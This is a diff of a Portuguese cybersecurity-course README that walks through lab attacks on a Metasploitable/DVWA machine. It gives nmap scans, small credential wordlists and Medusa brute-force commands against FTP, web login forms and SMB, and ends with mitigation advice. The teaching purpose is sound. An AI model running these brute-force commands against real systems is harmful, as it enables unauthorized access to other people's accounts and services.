@@ -1,6 +1,6 @@
 # CiberSant-Dio
 Tutorial e Repositorio de imagens do curso de Cibersegurança  Santander-DIO
-=============================================================================================================
+===========================================================================
 
 ATAQUES A PROTAS ABERTAS
 
@@ -12,7 +12,8 @@ password: kali
 *Metaspoitable Login: msfadmin
 password:msfadmin
 
-==============================================================================================================
+============================================================================
+
 2 - Passo: Configure ambas as maquinas(Ataque e Alvo) para rede Host-Only. Abras as maquinas e na maquina Alvo digite (ip a) para ver o endereço de ip da maquina alvo (192.168.56.102/24). Este sera o endereço usado na maquina de Ataque para fazer os ataques.
 
 2.1 - Na maquina de ataque, teste a conexão entre as maquinas usando o comando:
@@ -21,7 +22,8 @@ ping -c 3 192.168.56.102
 2.2 - Ainda na maquina de ataque, use o Nmap para escanear as portas mais comunmente abertas, digitando o comando a seguir:
 nmap -sV -p 21,22,80,445,139 192.168.56.102
 
-==============================================================================================================
+=============================================================================
+
 3 - Passo: Agora que vimos que o serviço de ftp esta open vamos tentar logar nele usando o comando:
 ftp 192.168.56.102
 
@@ -35,13 +37,15 @@ echo -e 'user\nmsfadmin\nadmin\nroot' > users.txt
 3.2- Assim como comentado acima, o mesmo deve ser feito para senhas.Criando uma lista de senhas:
 echo -e '123456\npassword\nqwerty\nmsfadmin' > pass.txt
 
-===============================================================================================================
+================================================================================
+
 4 - Passo: Utilizando o Meduza para testar todas as combinaçoes de usuarios e senhas, digite:
 medusa -h 192.168.56.102 -U users.txt -P pass.txt -M ftp -t 6
 
 Obs: Na resposta, o usuario e senha corretos, quando testados pelo medusa apontam [SUCCESS]. Teste os resulatdos obtidos e voce conseguira logar no serviço fpt.
 
-==============================================================================================================
+=================================================================================
+
 ATAQUES A FORMULARIOS WEB
 
 1 - Passo:No navegador de maquina de Ataque:
@@ -54,7 +58,8 @@ medusa -h 192.168.56.102 -U users.txt -P pass.txt -M http \ -m PAGE: '/dvwa/logi
 
 Obs: Teste os resultados com status SUCCESS para logar no formulario. Geralmente o primeiro Success do resultado e o login e senha valido.
 
-==============================================================================================================
+==================================================================================
+
 ATAQUES EM SERVIÇOS DISPONIBILIZADOS E COMPARTILHADOS
 
 1 - Passo: Aqui o objetivo e atacar os serviços disponibilizados e mal configurados pelo adminstrador, dentro de uma empresa ou instiruição.
@@ -70,7 +75,8 @@ medusa -h 192.168.56.102 -U users.txt -P pass.txt -M smbnt -t 2 -T 50
 
 Obs:Para testar se o 'ACCOUNT FOUND' encontrado corresponde mesmo a senha do administrador voce pode fazer o login direto digitando abaixo e testando os resultados: smbclient -L //192.168.56.102 
 
-==============================================================================================================
+====================================================================================
+
 MANEIRAS DE MITIGAR OS ATAQUES ENSINADOS AQUI
 
 *Deixe aberto somente portas de serviço essenciais.
